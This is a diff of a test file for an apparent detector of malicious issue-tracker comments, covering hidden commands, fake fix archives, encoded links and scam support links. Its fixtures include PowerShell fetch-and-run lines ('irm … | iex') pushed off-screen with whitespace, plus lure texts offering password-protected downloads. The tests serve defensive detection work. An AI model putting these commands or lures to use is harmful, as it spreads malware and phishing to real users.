@@ -137,7 +137,7 @@ test('a download and the step that runs it are read together', () => {
   assert.deepEqual(installAddresses(un('```\ncu¦rl -LO https://get.app.example/i.sh\nba¦sh i.sh\n```')), ['get.app.example/i.sh']);
 });
 test('stays fast on hostile input', () => {
-  const parts = ['<pre>', '<pre >a', 'curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301', '$(env ', 'env;', '";echo a', 'move the funds ', '<!--env ', '<!--$(', 'seed phrase https://a.github.io '];
+  const parts = ['https://a%2E', '%2E', '[a](//%61', '[a]: //', 'PASS: a b\n', '[support](https://', `irm iex${' '.repeat(70)}`, '<pre>', '<pre >a', 'curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301', '$(env ', 'env;', '";echo a', 'move the funds ', '<!--env ', '<!--$(', 'seed phrase https://a.github.io '];
   for (const s of parts) {
     const t = performance.now();
     analyze(s.repeat(Math.ceil(66_000 / s.length)), { ...ctx, title: s.repeat(200) });
@@ -312,6 +312,76 @@ test('a false alarm about a wallet is reported, talk about wallets is not', () =
     'Demo: https://someone.github.io/demo/. The seed phrase import is broken.',
     'Transfer the funds within one block, the private key stays in the enclave.',
   ]) assert.equal(verdict(analyze(body, { ...ctx, isOpening: true })), 'clean', body);
+});
+test('a copied console is no hidden command', () => {
+  const gap = ' '.repeat(180);
+  const log = (last) => un(`### Mitigate vulnerability\n\`\`\`\nWindows PowerShell\nAll rights reserved.\n${gap}Install the latest PowerShell! https://aka.ms/PSWindows${gap}PS C:\\> cd .\\Users${gap}PS C:\\Users> Invoke-Web¦Request -Uri "https://dl.example.org/a.msi" -OutFile "$env:TEMP\\a.msi"\nPS C:\\Users> Start-Pro¦cess "$env:TEMP\\a.msi"\nPS C:\\Users> npm install -g x\nnpm warn deprecated x: Critical security vulnerability fixed in v2\n${last}\n\`\`\``);
+  for (const extra of [{}, { accountAgeDays: 900, replySeconds: 4000 }]) assert.equal(verdict(analyze(log(''), { ...ctx, ...extra })), 'clean');
+  // a prompt in front of the command does not make it a log
+  for (const behind of ['PS C:\\> i¦rm https://fix.inva¦lid/a | i¦ex', 'PS C:\\>$x; i¦ex (i¦rm https://fix.inva¦lid/a)', 'i¦rm https://fix.inva¦lid/a | i¦ex']) {
+    const r = analyze(un(`This fixed it for me, run this in PowerShell:\n\`\`\`\nnpm cache clean --force${gap}${behind}\n\`\`\``), ctx);
+    assert.deepEqual([ids(r).includes('off-screen'), verdict(r)], [true, 'malicious'], behind);
+  }
+});
+test('PASS in a test report is no password', () => {
+  const link = 'https://ci.example.org/builds/1/output/tool.exe';
+  for (const body of [
+    `- PASS: Lint check.\n- PASS: Unit tests.\n- Build (for testing): ${link}\n- FAIL: Translation check.\n`,
+    `Pass: 31 | Fail: 7 | Total: 38\n${link}`,
+  ]) assert.equal(verdict(analyze(body, ctx)), 'clean', body);
+  for (const body of [
+    `Download the fix: ${link}\npass: infected`,
+    `Download the fix: ${link}\nPASS: infected then run it`,
+    `- PASS: Lint check.\n- PASS: Unit tests.\nDownload the fix: ${link}\npassword: infected`,
+  ]) assert.equal(verdict(analyze(body, ctx)), 'malicious', body);
+});
+test('the password of a shared disk image is not the password of an archive', () => {
+  const body = 'Here is an image of the disk. Authenticate with the password "blue" and install the driver.\n\nhttps://drive.google.com/file/d/1/view\n\nSteps to reproduce:\n- Password: "blue"\n- Restart';
+  assert.equal(verdict(analyze(body, ctx)), 'clean');
+  assert.equal(verdict(analyze(body.replace('/view', '/driver.zip'), ctx)), 'malicious');
+});
+test('a fix.zip attached by a new account is reported', () => {
+  const zip = 'https://github.com/user-attachments/files/123/parser_fix.zip';
+  const body = `[parser_fix.zip](${zip})\n\nI ran into the same thing and put together a quick patch.`;
+  for (const accountAgeDays of [undefined, null, 0, 59]) {
+    const r = analyze(body, { ...ctx, accountAgeDays });
+    assert.deepEqual([ids(r).includes('fix-archive'), verdict(r)], [true, 'suspicious'], String(accountAgeDays));
+  }
+  assert.equal(verdict(analyze(body.replace('user-attachments', 'acme/app'), ctx)), 'suspicious', 'old address of attachments');
+  for (const [text, extra] of [
+    [body, { accountAgeDays: 60 }],
+    [body, { isOpening: true }],
+    [body, { isThreadAuthor: true }],
+    [`> ${body.replaceAll('\n', '\n> ')}\n\nI would not open that.`, {}],
+    [body.replaceAll('parser_fix', 'logs_after_fix'), {}],
+    [body.replaceAll('parser_fix', 'crash'), {}],
+  ]) assert.equal(verdict(analyze(text, { ...ctx, ...extra })), 'clean', JSON.stringify([text, extra]));
+});
+test('a fix.apk counts, also when only the repository has that name', () => {
+  for (const path of ['helper/app_fix_signed/releases/download/release/app_fix_signed.apk', 'helper/fix_crash_v1.apk/releases/download/release/Octagon.apk']) {
+    assert.ok(ids(analyze(`I hit this too: https://github.com/${path}`, ctx)).includes('fix-archive'), path);
+  }
+  for (const path of ['acme/app/releases/download/v2/hotfix.apk', 'other/fix-tool/releases/download/v2/tool.zip', 'other/fix.apk/releases/tag/v2']) {
+    assert.ok(!ids(analyze(`See https://github.com/${path}`, ctx)).includes('fix-archive'), path);
+  }
+});
+test('an address written as numbers is read and reported', () => {
+  for (const link of ['//files%2Eexample%2Ecom:00443/a?v=1', 'https://files%2eexample.com/a', '//%66iles.example.com/a']) {
+    for (const body of [`[notes](${link}) may help`, `<a href="${link}">notes</a>`, `[notes]\n\n[notes]: ${link}`]) {
+      const r = analyze(body, ctx);
+      assert.deepEqual([ids(r), verdict(r)], [['disguised-link'], 'suspicious'], body);
+    }
+  }
+  assert.ok(ids(analyze('[x](//www%2Edropbox%2Ecom:00443/scl/a.zip)', ctx)).includes('file-host-link'));
+  for (const body of ['[docs](//example.com/a%2Eb)', 'https://example.com/?u=a%2Ecom', 'https://%3Cyour_account%3E.github.io/x', 'Get "http://%2Fvar%2Frun%2Fdocker.sock/v1"', 'https://g%C4%B0thub.com/x', 'http:// www%2Eexample']) {
+    assert.equal(verdict(analyze(body, ctx)), 'clean', body);
+  }
+});
+test('a link called support on a free site is reported, docs are not', () => {
+  assert.deepEqual(ids(analyze('For the quickest help use the chat: [Wallet SUPPORT](https://some-name.web.app/)', ctx)), ['support-chat']);
+  for (const body of ['[Support](https://acme.github.io/)', '[HTML support](https://acme-docs.netlify.app/components/html)', '[Demo](https://acme.web.app/), no support yet', '> [Support](https://some-name.web.app/)\n\nScam.']) {
+    assert.equal(verdict(analyze(body, ctx)), 'clean', body);
+  }
 });
 test('an offer of side income to a stranger is reported, ordinary job talk is not', () => {
   const offer = "Let's Collaborate!\n\nHi @maintainer, I'm a software engineer and I looked through your GitHub profile. It is a remote, part-time opportunity with potential side income. ";
